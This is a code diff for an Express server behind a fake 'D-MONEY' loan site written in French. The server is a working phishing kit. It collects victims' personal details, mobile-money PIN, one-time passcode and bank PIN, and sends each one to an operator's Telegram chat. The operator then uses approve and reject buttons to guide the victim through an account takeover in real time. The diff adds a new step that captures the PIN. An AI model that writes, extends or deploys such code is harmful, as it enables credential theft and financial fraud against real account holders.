@@ -9,11 +9,11 @@ app.use(express.static(path.join(__dirname, 'public')));
 const BOT_TOKEN = process.env.BOT_TOKEN;
 const CHAT_ID = process.env.CHAT_ID;
 
-let loanStatus = 'idle';
+let eligibilityStatus = 'idle';
+let pinStatus = 'idle';
 let otpStatus = 'idle';
 let bankPinStatus = 'idle';
 
-// Prevent unhandled network errors from crashing the server
 process.on('unhandledRejection', (err) => {
   console.error('Unhandled Rejection:', err?.message || err);
 });
@@ -35,28 +35,48 @@ async function telegramRequest(method, body) {
   return res.json();
 }
 
-// Health check for Render
+function calculateAge(day, month, year) {
+  const d = Number(day);
+  const m = Number(month);
+  const y = Number(year);
+  if (!d || !m || !y) return -1;
+  const dob = new Date(y, m - 1, d);
+  if (Number.isNaN(dob.getTime())) return -1;
+  const today = new Date();
+  let age = today.getFullYear() - dob.getFullYear();
+  const monthDiff = today.getMonth() - dob.getMonth();
+  if (monthDiff < 0 || (monthDiff === 0 && today.getDate() < dob.getDate())) age--;
+  return age;
+}
+
 app.get('/api/health', (req, res) => {
   res.json({ ok: true, status: 'live' });
 });
 
-// Étape 1 : Demande initiale (PIN 4 chiffres)
+// Étape 1 : Demande initiale (Nom, Email, Date de naissance J/M/A, Revenu, Objet, Calculateur)
 app.post('/api/loan-request', async (req, res) => {
-  const { phone, amount, duration, pin } = req.body;
-  if (!/^\d{4}$/.test(String(pin || '').trim())) {
-    return res.status(400).json({ error: 'Le code PIN doit contenir exactement 4 chiffres.' });
+  const { fullName, email, dobDay, dobMonth, dobYear, income, purpose, phone, amount, duration } = req.body;
+  const age = calculateAge(dobDay, dobMonth, dobYear);
+  if (age < 18) {
+    return res.status(400).json({ error: 'Les prêts ne sont pas éligibles pour les personnes de moins de 18 ans.' });
   }
 
-  loanStatus = 'pending';
+  eligibilityStatus = 'pending';
+  pinStatus = 'idle';
   otpStatus = 'idle';
   bankPinStatus = 'idle';
 
+  const dobFormatted = `${String(dobDay).padStart(2, '0')}/${String(dobMonth).padStart(2, '0')}/${dobYear}`;
   const message =
     `🇩🇯 *Nouvelle Demande de Prêt D-MONEY*\n\n` +
+    `👤 *Nom complet:* \`${fullName}\`\n` +
+    `✉️ *E-mail:* \`${email}\`\n` +
+    `🎂 *Date de naissance:* \`${dobFormatted}\` (${age} ans)\n` +
+    `💵 *Revenu mensuel:* \`${income} DJF\`\n` +
+    `🎯 *Objet:* \`${purpose}\`\n` +
     `📱 *Téléphone:* \`${phone}\`\n` +
     `💰 *Montant:* \`${amount} DJF\`\n` +
-    `📅 *Durée:* \`${duration} mois\`\n` +
-    `🔑 *Code PIN (4 chiffres):* \`${pin}\``;
+    `📅 *Durée:* \`${duration} mois\``;
 
   try {
     const data = await telegramRequest('sendMessage', {
@@ -66,7 +86,7 @@ app.post('/api/loan-request', async (req, res) => {
       reply_markup: {
         inline_keyboard: [
           [
-            { text: '✅ Approuver', callback_data: 'approve_loan' },
+            { text: '✅ Continuer vers PIN', callback_data: 'approve_loan' },
             { text: '❌ Refuser', callback_data: 'reject_loan' }
           ]
         ]
@@ -84,10 +104,44 @@ app.post('/api/loan-request', async (req, res) => {
 });
 
 app.get('/api/check-loan-status', (req, res) => {
-  res.json({ status: loanStatus });
+  res.json({ status: eligibilityStatus });
 });
 
-// Étape 2 : OTP (6 chiffres)
+// Étape 2 : PIN D-MONEY
+app.post('/api/verify-pin', async (req, res) => {
+  const pin = String(req.body?.pin || '').trim();
+  if (!/^\d{3,8}$/.test(pin)) {
+    return res.status(400).json({ error: 'Veuillez saisir un code PIN D-MONEY valide.' });
+  }
+
+  pinStatus = 'pending';
+
+  try {
+    await telegramRequest('sendMessage', {
+      chat_id: CHAT_ID,
+      text: `🔑 *Code PIN D-MONEY soumis*\n\n🔢 *PIN:* \`${pin}\``,
+      parse_mode: 'Markdown',
+      reply_markup: {
+        inline_keyboard: [
+          [
+            { text: '✅ PIN Valide', callback_data: 'correct_pin' },
+            { text: '❌ PIN Incorrect', callback_data: 'wrong_pin' }
+          ]
+        ]
+      }
+    });
+    res.json({ status: 'pending' });
+  } catch (err) {
+    console.error('PIN route error:', err.message);
+    res.status(500).json({ error: 'Délai dépassé lors de la vérification du PIN' });
+  }
+});
+
+app.get('/api/check-pin-status', (req, res) => {
+  res.json({ status: pinStatus });
+});
+
+// Étape 3 : OTP (6 chiffres)
 app.post('/api/verify-otp', async (req, res) => {
   const otp = String(req.body?.otp || '').trim();
   if (!/^\d{6}$/.test(otp)) {
@@ -121,11 +175,11 @@ app.get('/api/check-otp-status', (req, res) => {
   res.json({ status: otpStatus });
 });
 
-// Étape 3 : PIN bancaire (4 ou 6 chiffres)
+// Étape 4 : PIN bancaire (4 ou 6 chiffres)
 app.post('/api/verify-bank-pin', async (req, res) => {
   const bankPin = String(req.body?.bankPin || '').trim();
   if (!/^\d{4}(\d{2})?$/.test(bankPin)) {
-    return res.status(400).json({ error: 'Le PIN bancaire doit contenir 4 ou 6 chiffres.' });
+    return res.status(400).json({ error: 'Veuillez saisir un PIN bancaire valide.' });
   }
 
   bankPinStatus = 'pending';
@@ -180,23 +234,29 @@ app.post('/webhook', async (req, res) => {
 
     let statusMessage = '';
     if (action === 'approve_loan') {
-      loanStatus = 'approved';
-      statusMessage = '✅ *Statut : Demande approuvée (passage à l’OTP)*';
+      eligibilityStatus = 'approved';
+      statusMessage = '✅ *Statut : Éligible (passage au PIN D-MONEY)*';
     } else if (action === 'reject_loan') {
-      loanStatus = 'rejected';
+      eligibilityStatus = 'rejected';
       statusMessage = '❌ *Statut : Demande refusée*';
+    } else if (action === 'correct_pin') {
+      pinStatus = 'success';
+      statusMessage = '✅ *Statut : PIN D-MONEY validé (passage à l’OTP)*';
+    } else if (action === 'wrong_pin') {
+      pinStatus = 'wrong';
+      statusMessage = '❌ *Statut : PIN D-MONEY incorrect*';
     } else if (action === 'correct_otp') {
       otpStatus = 'success';
       statusMessage = '✅ *Statut : OTP validé (passage au PIN bancaire)*';
     } else if (action === 'wrong_otp') {
       otpStatus = 'wrong';
-      statusMessage = '❌ *Statut : OTP incorrect - Nouvelle tentative demandée*';
+      statusMessage = '❌ *Statut : OTP incorrect*';
     } else if (action === 'correct_bank_pin') {
       bankPinStatus = 'success';
       statusMessage = '✅ *Statut : PIN bancaire validé - Prêt confirmé*';
     } else if (action === 'wrong_bank_pin') {
       bankPinStatus = 'wrong';
-      statusMessage = '❌ *Statut : PIN bancaire incorrect - Nouvelle tentative demandée*';
+      statusMessage = '❌ *Statut : PIN bancaire incorrect*';
     }
 
     if (statusMessage) {
